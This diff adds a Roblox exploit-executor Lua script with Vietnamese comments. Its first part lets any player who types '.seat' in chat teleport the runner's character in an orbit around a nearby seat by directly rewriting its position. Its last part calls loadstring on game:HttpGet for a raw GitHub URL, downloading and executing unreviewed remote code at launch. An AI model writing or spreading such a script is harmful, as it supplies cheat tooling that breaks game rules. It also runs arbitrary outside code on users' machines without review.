@@ -1,0 +1,180 @@
+local Players = game:GetService("Players")
+local TextChatService = game:GetService("TextChatService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Workspace = game:GetService("Workspace")
+local lp = Players.LocalPlayer
+
+-- === 1. CẤU HÌNH TELE / XOAY QUANH GHẾ (.seat) ===
+local ANCHOR_POS = Vector3.new(-297.65, 73.06, 282.30)
+local SEAT_RADIUS = 24
+local ORBIT_RADIUS = 3.2
+local ORBIT_CYCLES = 28
+local ORBIT_STEP_DELAY = 0.14
+local HOLD_SECONDS = 5
+local TRIGGER_CMD = ".seat"
+
+local function clearMovers(root)
+	for _, obj in ipairs(root:GetChildren()) do
+		if obj:IsA("BodyMover") or obj:IsA("LinearVelocity") or obj:IsA("AlignPosition") or obj:IsA("VectorForce") or obj:IsA("BodyVelocity") or obj:IsA("BodyPosition") then
+			pcall(function() obj:Destroy() end)
+		end
+	end
+end
+
+local function findNearestSeat(pos, radius)
+	local best, bestDist = nil, radius
+	for _, v in ipairs(Workspace:GetDescendants()) do
+		if (v:IsA("Seat") or v:IsA("VehicleSeat")) and not v.Occupant then
+			local d = (v.Position - pos).Magnitude
+			if d < bestDist then
+				bestDist = d
+				best = v
+			end
+		end
+	end
+	return best
+end
+
+local function placeAt(root, cf)
+	pcall(function()
+		root.Anchored = false
+		clearMovers(root)
+		root.AssemblyLinearVelocity = Vector3.zero
+		root.AssemblyAngularVelocity = Vector3.zero
+		root.CFrame = cf
+	end)
+end
+
+local function trySit(seat, hum)
+	if not seat then
+		pcall(function() hum.Sit = true end)
+		return false
+	end
+	pcall(function() seat.Disabled = false end)
+	pcall(function() seat:Sit(hum) end)
+	pcall(function() hum.Sit = true end)
+	return hum.SeatPart == seat
+end
+
+local busy = false
+local lastFire = 0
+local function orbitAndSit(senderName)
+	if busy or (os.clock() - lastFire) < 0.8 then return end
+	busy = true
+	lastFire = os.clock()
+
+	task.spawn(function()
+		local ok, err = pcall(function()
+			local char = lp.Character or lp.CharacterAdded:Wait()
+			local root = char:WaitForChild("HumanoidRootPart")
+			local hum = char:WaitForChild("Humanoid")
+
+			local seat = findNearestSeat(ANCHOR_POS, SEAT_RADIUS)
+			local center = seat and seat.Position or ANCHOR_POS
+			local seated = false
+
+			warn("[SEAT_ORBIT] from=", senderName, "| center=", math.floor(center.X), math.floor(center.Y), math.floor(center.Z), "| seat=", seat and seat:GetFullName() or "NONE")
+
+			hum:SetStateEnabled(Enum.HumanoidStateType.Jumping, false)
+
+			for i = 1, ORBIT_CYCLES do
+				if not root or not root.Parent then break end
+				if seat and hum.SeatPart == seat then
+					seated = true
+					break
+				end
+
+				local angle = (i / 6) * math.pi * 2
+				local r = (i % 4 == 0) and 0.4 or ORBIT_RADIUS
+				local yBob = (i % 2 == 0) and 1.1 or 2.2
+				local offset = Vector3.new(math.cos(angle) * r, yBob, math.sin(angle) * r)
+				local orbitCF = CFrame.lookAt(center + offset, center + Vector3.new(0, 1.2, 0))
+
+				placeAt(root, orbitCF)
+				if trySit(seat, hum) then
+					seated = true
+					break
+				end
+				task.wait(ORBIT_STEP_DELAY)
+			end
+
+			local deadline = os.clock() + HOLD_SECONDS
+			local tick = 0
+			while os.clock() < deadline do
+				if not root or not root.Parent then break end
+				if seat and hum.SeatPart == seat then
+					seated = true
+					break
+				end
+				tick += 1
+				local angle = tick * 0.85
+				local holdCF = CFrame.new(center + Vector3.new(math.cos(angle) * 1.4, 1.4, math.sin(angle) * 1.4))
+				placeAt(root, holdCF)
+				if seat and not seat.Occupant then
+					trySit(seat, hum)
+				end
+				task.wait(0.22)
+			end
+
+			hum:SetStateEnabled(Enum.HumanoidStateType.Jumping, true)
+			warn("[SEAT_ORBIT] done | seated=", tostring(seated), "| seatPart=", tostring(hum.SeatPart))
+		end)
+		if not ok then warn("[SEAT_ORBIT_ERR]", err) end
+		busy = false
+	end)
+end
+
+local function onMsg(plrOrName, msg)
+	if type(msg) ~= "string" then return end
+	local cleanMsg = string.lower(string.match(msg, "^%s*(.-)%s*$") or "")
+	if cleanMsg ~= TRIGGER_CMD then return end
+
+	local sender = typeof(plrOrName) == "Instance" and plrOrName.Name or tostring(plrOrName or "unknown")
+	orbitAndSit(sender)
+end
+
+local hooked = {}
+local function hookPlayer(plr)
+	if not plr or hooked[plr] then return end
+	hooked[plr] = true
+	pcall(function()
+		plr.Chatted:Connect(function(m) onMsg(plr, m) end)
+	end)
+end
+for _, p in ipairs(Players:GetPlayers()) do hookPlayer(p) end
+Players.PlayerAdded:Connect(hookPlayer)
+
+pcall(function()
+	if TextChatService and TextChatService.MessageReceived then
+		TextChatService.MessageReceived:Connect(function(m)
+			if m and m.TextSource then
+				local p = Players:GetPlayerByUserId(m.TextSource.UserId)
+				onMsg(p or m.TextSource.Name, m.Text)
+			end
+		end)
+	end
+end)
+
+pcall(function()
+	local events = ReplicatedStorage:FindFirstChild("DefaultChatSystemEvents")
+	local onDone = events and events:FindFirstChild("OnMessageDoneFiltering")
+	if onDone and onDone:IsA("RemoteEvent") then
+		onDone.OnClientEvent:Connect(function(data)
+			if type(data) == "table" then
+				onMsg(tostring(data.FromSpeaker or ""), tostring(data.Message or ""))
+			end
+		end)
+	end
+end)
+
+warn("[SEAT_ORBIT] Ready (ANY player -> .seat):", lp.Name)
+
+-- === 2. CHẠY LOADER CỦA BẠN ===
+task.spawn(function()
+	local ok, err = pcall(function()
+		loadstring(game:HttpGet("https://raw.githubusercontent.com/ProVip247/RealKid-NewUpdates/refs/heads/main/Lua"))()
+	end)
+	if not ok then
+		warn("[LOADER_ERR]", err)
+	end
+end)
